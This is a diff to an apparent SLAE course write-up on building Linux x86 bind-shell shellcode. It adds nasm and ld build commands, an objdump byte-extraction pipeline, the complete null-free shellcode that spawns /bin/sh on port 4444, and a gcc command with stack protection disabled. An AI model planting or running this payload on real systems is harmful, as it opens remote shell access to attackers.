@@ -178,9 +178,28 @@ We build the executable with nasm and ld:
 sebi@slae:~/01_bindshell$ nasm -f elf32 -o 01_bindshell.o 01_bindshell.asm 
 sebi@slae:~/01_bindshell$ ld -o 01_bindshell 01_bindshell.o
 ```
+This executable can be now be run to spawn the bind shell:
+
+![netcat proof](images/01_bindshell/netcat.png)
+
+But for a real useable shellcode we have to check if it has no nullbytes and can be injected in another programm. We use objdump for checking the bytes (only a part of the output:
+
+![objdump nullbyte check](images/01_bindshell/netcat.png)
+
+And with the following command wie create the copyable byte representation:
+```
+sebi@slae:~/01_bindshell$ objdump -d 01_bindshell | grep '[0-9a-f]:'|grep -v 'file'|cut -f2 -d:|cut -f1-8 -d' '|tr -s ' '|tr '\t' ' '|sed 's/ $//g'|sed 's/ /\\x/g'|paste -d '' -s |sed 's/^/"/'|sed 's/$/"/g'
+"\x31\xc0\xb0\x66\x31\xdb\xb3\x01\x31\xd2\x52\x53\x6a\x02\x89\xe1\xcd\x80\x89\xc6\x31\xc0\xb0\x66\x43\x52\x66\x68\x11\x5c\x66\x6a\x02\x89\xe1\x6a\x10\x51\x56\x89\xe1\xcd\x80\x31\xc0\xb0\x66\x31\xdb\xb3\x04\x52\x56\x89\xe1\xcd\x80\x31\xc0\xb0\x66\x31\xdb\xb3\x05\x52\x52\x56\x89\xe1\xcd\x80\x89\xc6\x89\xf3\x31\xc9\xb1\x02\x31\xc0\xb0\x3f\xcd\x80\x49\x79\xf7\x31\xc0\xb0\x0b\x31\xc9\x31\xd2\x52\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\xcd\x80"
+sebi@slae:~/01_bindshell$ 
+```
+This byte representation will be used in sctest.c to run the shellcode after compiling:
+
+```
+sebi@slae:~/01_bindshell$ gcc -fno-stack-protector -z execstack sctest.c -o shellcode
+```
 
 Execute it and connect with netcat:
-![netcat proof](images/01_bindshell/netcat.png)
+![netcat proof](images/01_bindshell/sctest.png)
 
 It works like expected :).
 
